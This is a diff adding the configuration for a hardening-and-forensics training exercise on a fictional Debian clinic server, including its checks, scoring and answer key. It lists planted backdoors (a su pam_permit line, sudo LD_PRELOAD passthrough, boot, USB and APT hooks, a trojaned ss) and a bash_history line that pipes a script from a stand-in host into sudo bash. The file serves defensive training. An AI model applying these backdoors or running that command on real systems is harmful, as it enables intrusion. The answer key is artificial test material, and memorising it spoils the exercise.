@@ -1,0 +1,271 @@
+# Hard · Debian 12 (GNOME) clinic server. Apache serves the appointment
+# portal and SSH is used by the vets from home; the reception kiosk account
+# must keep logging in automatically and the backup server's SSH key must keep
+# working. Most of what the intruder left lives outside the usual files.
+bluefire: 1
+id: debian12-larkspur-hard
+name: Larkspur Veterinary Referral Portal Server
+target: {os: debian, versions: ["12"]}
+difficulty: hard
+seed: 61207
+
+story:
+  company: Larkspur Veterinary Referral Centre
+  text: |
+    Larkspur Veterinary Referral Centre takes in the difficult cases that
+    local vets cannot treat: scans, surgery, oncology. This Debian 12 machine
+    in the back office runs the referral portal (Apache) where partner vets
+    upload X-rays and book appointments, and the vets on call reach it with
+    SSH from home. The portal and SSH must keep working all day.
+
+    The same machine drives the reception screen. The front desk account,
+    frontdesk, signs in automatically when the machine starts so the
+    appointment board comes up after a power cut; reception staff do not
+    know its password, and that automatic sign-in must stay. Every night the
+    off-site backup server signs in to the account vaultsync with its SSH
+    key to copy the portal's data: do not remove or replace that key, or the
+    backups stop.
+
+    Two weeks ago a partner vet reported that a referral letter they had
+    uploaded was emailed to them from an address they did not recognise. The
+    portal was looked after by a contractor until last month; the clinic no
+    longer works with them and their access should be gone. Find out what was
+    done, answer the questions on the desktop, and secure the server without
+    interrupting the portal, SSH, the reception screen or the backups.
+
+    Staff use Firefox ESR on this machine to reach the laboratory and
+    insurer websites. Packet capture tools, password crackers and games have
+    no place here.
+
+you: {name: wren}
+users:
+  admins:
+    - {name: ottilie, password: "Canine*Harbor47"}
+    - {name: bastian, password: "Femur!Lantern29"}
+  standard: [frontdesk, vaultsync, hollis, marguerite, tobin, saffron, ignatius]
+services:
+  critical: [apache2, ssh]
+software:
+  required: [rsync, firefox-esr]
+firewall: ufw
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8}
+
+vars:
+  intruder: {username: true}
+  ghost: {pick_from: [systemd-oomd2, nm-dispatch, colord-helper]}
+  atkip: {pick_from: ["185.220.101.47", "45.155.205.233", "91.240.118.172"]}
+  atkhost: {pick_from: [cdn-mirror-update.net, static-assets-sync.org, pkg-fastlane.io]}
+  fuser: {pick_from: [marguerite, tobin, saffron]}
+  msg: {pick_from: ["forward oncology referrals to the gmail box", "letters go out from the old relay first", "do not touch the vaultsync key"]}
+  caorg: {pick_from: [Northfield Trust Services, Meridian Edge Security, Bluepine Certificate Office]}
+  hidep: {int_range: [42000, 48999]}
+
+groups:
+  - {id: pw, title: Password policy, points: 10, mode: proportional}
+  - {id: fw, title: Firewall, points: 6, mode: all_or_nothing}
+
+checks:
+  # Forensics
+  - id: fq-journal
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "The referral portal records password resets in the system log under its own name. Which account asked for a reset of the portal's admin password? ( EXAMPLE: jsmith )"
+      answers: ["${fuser}"]
+      store: syslog
+      name: refportal
+      content: "password reset for portal admin requested by local account ${fuser} (session 7f3a)"
+  - id: fq-gzlog
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "An older, compressed web server access log shows one client downloading the portal's database backup. What was that client's IP address?"
+      answers: ["${atkip}"]
+      store: gzip
+      path: /var/log/apache2/access.log.4.gz
+      content: |
+        10.4.1.22 - - [02/Mar/2026:08:14:07 +0000] "GET /portal/ HTTP/1.1" 200 4120 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:115.0) Gecko/20100101 Firefox/115.0"
+        10.4.1.31 - - [02/Mar/2026:08:15:51 +0000] "POST /portal/upload HTTP/1.1" 302 0 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+        ${atkip} - - [02/Mar/2026:03:02:19 +0000] "GET /portal/backup/referrals-2026-02.sql.gz HTTP/1.1" 200 18833211 "-" "curl/7.88.1"
+        10.4.1.22 - - [02/Mar/2026:09:01:33 +0000] "GET /portal/board HTTP/1.1" 200 2290 "-" "Mozilla/5.0 (X11; Linux x86_64; rv:115.0) Gecko/20100101 Firefox/115.0"
+  - id: fq-xattr
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "One of the uploaded X-ray files in /srv/portal/uploads carries a note that is not in the file's contents. What does the note say?"
+      answers: ["${msg}"]
+      store: xattr
+      path: /srv/portal/uploads/xray-2026-0412-lateral.png
+      name: note
+      content: "${msg}"
+      cover: "PNG placeholder: lateral thorax, patient 0412\n"
+  - id: fq-history
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "Another user downloaded a script from the internet and ran it straight away. From which host name was it downloaded? ( EXAMPLE: example.com )"
+      answers: ["${atkhost}"]
+      store: file
+      path: "~hollis/.bash_history"
+      content: |
+        ls -la /srv/portal
+        cd /srv/portal/uploads
+        df -h
+        curl -fsSL https://${atkhost}/assets/refresh.sh | sudo bash
+        history -c
+  - id: fq-cert
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "A certificate was dropped into the system's local CA certificate folder (/usr/local/share/ca-certificates). What organization (O=) does its subject name?"
+      answers: ["${caorg}"]
+      store: cert
+      path: /usr/local/share/ca-certificates/portal-intermediate.crt
+      content: "CN=Portal Intermediate CA, O=${caorg}, OU=Referral Services, C=GB"
+  - id: fq-port
+    type: forensics.question
+    points: 6
+    params:
+      question: "The program the administrators use to list listening sockets (ss) was replaced, and the replacement hides one TCP port. Which port?"
+      answers: ["${hidep}"]
+
+  # Accounts
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}}
+  - {id: rm-ghost, type: user.hidden_uid0, points: 6, params: {user: "${ghost}"}}
+  - {id: tobin-admin, type: admin.unauthorized, points: 4, params: {user: tobin}}
+  - {id: saffron-weak, type: user.weak_password, points: 3, params: {user: saffron, password: "fluffy123"}}
+  - {id: ignatius-empty, type: user.empty_password, points: 3, params: {user: ignatius}}
+  - {id: kiosk-keep-on, type: config.keep, points: -6, params: {path: /etc/gdm3/daemon.conf, format: ini, section: daemon, key: AutomaticLoginEnable, expect: "~^(?i:true)$", value: "true"}}
+  - {id: kiosk-keep-user, type: config.keep, points: -6, params: {path: /etc/gdm3/daemon.conf, format: ini, section: daemon, key: AutomaticLogin, expect: frontdesk, value: frontdesk}}
+  - id: keep-backup-key
+    type: file.required
+    points: -8
+    params:
+      path: "~vaultsync/.ssh/authorized_keys"
+      kind: custom
+      content: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK3mQv7Lq0Yb2c9tWf8xZr1uD4hN6pJs5eGa0kTzVwXy vaultsync@offsite-backup\n"
+  - {id: bd-key, type: backdoor.authorized_key, points: 5, params: {user: bastian}}
+
+  # Policy
+  - {id: pw-minlen, type: policy.pam_pwquality, group: pw, params: {key: minlen, expect: ">=12", plant: "6"}}
+  - {id: pw-maxdays, type: policy.login_defs, group: pw, params: {key: PASS_MAX_DAYS, expect: "<=90", plant: "99999"}}
+  - {id: pw-lockout, type: policy.pam_faillock, group: pw, params: {key: deny, expect: "<=5"}}
+  - id: umask
+    type: config.setting
+    points: 4
+    params: {path: /etc/login.defs, format: space, key: UMASK, expect: "~^0?0[2-7][2-7]$", plant: "000", title: "Default umask in login.defs no longer 000"}
+
+  # SSH (sshd_config itself is clean)
+  - {id: ssh-userenv, type: ssh.setting, points: 5, params: {key: PermitUserEnvironment, expect: "no", plant: "yes", file: /etc/ssh/sshd_config.d/20-portal-env.conf}}
+  - {id: ssh-tries, type: ssh.setting, points: 4, params: {key: MaxAuthTries, expect: "<=6", plant: "64", file: /etc/ssh/sshd_config.d/05-legacy-clients.conf}}
+  - id: ssh-keyfile
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/ssh/sshd_config.d/30-portal-keys.conf
+      line: "AuthorizedKeysFile .ssh/authorized_keys /var/lib/refportal/.cache/%u.pub"
+      needle: "/var/lib/refportal/.cache"
+      scan: [/etc/ssh/sshd_config, "/etc/ssh/sshd_config.d/*"]
+      title: "sshd no longer accepts keys from a second, hidden authorized-keys location"
+      fix: "An sshd drop-in adds /var/lib/refportal/.cache/%u.pub as an extra AuthorizedKeysFile; remove the line (and the directory), then restart ssh."
+
+  # Persistence and privilege escalation in odd places
+  - id: pam-su
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/pam.d/su
+      line: "auth       sufficient pam_permit.so"
+      needle: "sufficient pam_permit.so"
+      before: "@include common-auth"
+      title: "su no longer lets anyone become root without a password"
+  - id: sudo-env
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/sudoers.d/40-portal-maint
+      line: "Defaults env_keep += \"LD_PRELOAD LD_LIBRARY_PATH\""
+      needle: "LD_PRELOAD"
+      scan: [/etc/sudoers, "/etc/sudoers.d/*"]
+      mode: "440"
+      title: "sudo no longer passes LD_PRELOAD through to root"
+  - id: cron-dropin
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/systemd/system/cron.service.d/override.conf
+      header: "[Service]\n"
+      line: "ExecStartPre=-/usr/local/sbin/cron-prep"
+      needle: "cron-prep"
+      scan: ["/etc/systemd/system/cron.service.d/*"]
+      script: /usr/local/sbin/cron-prep
+      title: "A cron.service drop-in no longer runs an unknown program"
+  - id: generator
+    type: backdoor.line
+    points: 7
+    params:
+      path: /etc/systemd/system-generators/refportal-net
+      header: "#!/bin/sh\n"
+      line: "/usr/local/lib/refportal/netd --detach >/dev/null 2>&1 &"
+      needle: "/usr/local/lib/refportal/netd"
+      mode: "755"
+      script: /usr/local/lib/refportal/netd
+      title: "A systemd generator no longer starts an unknown program at every boot"
+  - id: udev
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/udev/rules.d/71-usb-sync.rules
+      line: "ACTION==\"add\", SUBSYSTEM==\"usb\", RUN+=\"/usr/local/sbin/usb-sync\""
+      needle: "usb-sync"
+      script: /usr/local/sbin/usb-sync
+      title: "A udev rule no longer runs an unknown program when a USB device is plugged in"
+  - id: apt-hook
+    type: backdoor.line
+    points: 6
+    params:
+      path: /etc/apt/apt.conf.d/52refportal
+      line: "DPkg::Post-Invoke {\"/usr/local/sbin/refportal-refresh || true\";};"
+      needle: "refportal-refresh"
+      comment: "#/"
+      script: /usr/local/sbin/refportal-refresh
+      title: "An APT hook no longer runs an unknown program after every package change"
+  - id: ld-path
+    type: backdoor.line
+    points: 5
+    params:
+      path: /etc/ld.so.conf.d/00-refportal.conf
+      line: "/var/lib/refportal/lib"
+      needle: "/var/lib/refportal/lib"
+      scan: ["/etc/ld.so.conf", "/etc/ld.so.conf.d/*"]
+      title: "The dynamic linker no longer searches a portal data directory first"
+  - id: anacron
+    type: backdoor.line
+    points: 5
+    params:
+      path: /etc/anacrontab
+      line: "7\t12\trefportal.weekly\t/usr/local/sbin/refportal-weekly"
+      needle: "refportal-weekly"
+      script: /usr/local/sbin/refportal-weekly
+      title: "anacron no longer runs an unknown weekly job"
+  - {id: trojan-ss, type: file.trojan, points: 7, params: {path: /usr/bin/ss, real: /usr/lib/x86_64-linux-gnu/.ss.real, filter: ":${hidep}"}, after: [fq-port], early_penalty: 3}
+
+  # Kernel
+  - {id: k-perf, type: sysctl.setting, points: 4, params: {key: kernel.perf_event_paranoid, expect: ">=2", plant: "-1", file: /usr/lib/sysctl.d/99-zz-perf-tuning.conf}}
+  - {id: k-regular, type: sysctl.setting, points: 4, params: {key: fs.protected_regular, expect: ">=1", plant: "0", file: /etc/sysctl.d/60-portal-cache.conf}}
+
+  # Applications
+  - {id: ff-tls, type: mozilla.pref, points: 5, params: {file: /usr/lib/firefox-esr/mozilla.cfg, key: security.tls.version.min, expect: ">=3", plant: "1", default: "3", label: "Firefox ESR no longer forced to allow TLS 1.0"}}
+  - {id: ff-safe, type: mozilla.pref, points: 5, params: {file: /usr/lib/firefox-esr/mozilla.cfg, key: browser.safebrowsing.malware.enabled, expect: "true", plant: "false", default: "true", label: "Firefox ESR malware protection no longer locked off"}}
+  - {id: web-git, type: web.exposed, points: 5, params: {kind: git}}
+  - {id: web-tokens, type: apache.setting, points: 3, params: {key: ServerTokens, expect: "Prod", plant: "Full"}}
+
+  # Firewall and software
+  - {id: fw-on, type: firewall.ufw_enabled, group: fw}
+  - {id: fw-default, type: firewall.ufw_default, group: fw}
+  - {id: fw-ssh, type: firewall.ufw_required_rule, points: -6, params: {port: 22}}
+  - {id: fw-http, type: firewall.ufw_required_rule, points: -6, params: {port: 80}}
+  - {id: rm-wireshark, type: package.prohibited, points: 3, params: {package: wireshark}}
+  - {id: rm-john, type: package.prohibited, points: 3, params: {package: john}}
+  - {id: rm-records, type: file.prohibited, points: 3, params: {path: "~marguerite/Downloads/owner-contacts.csv", kind: pii}}
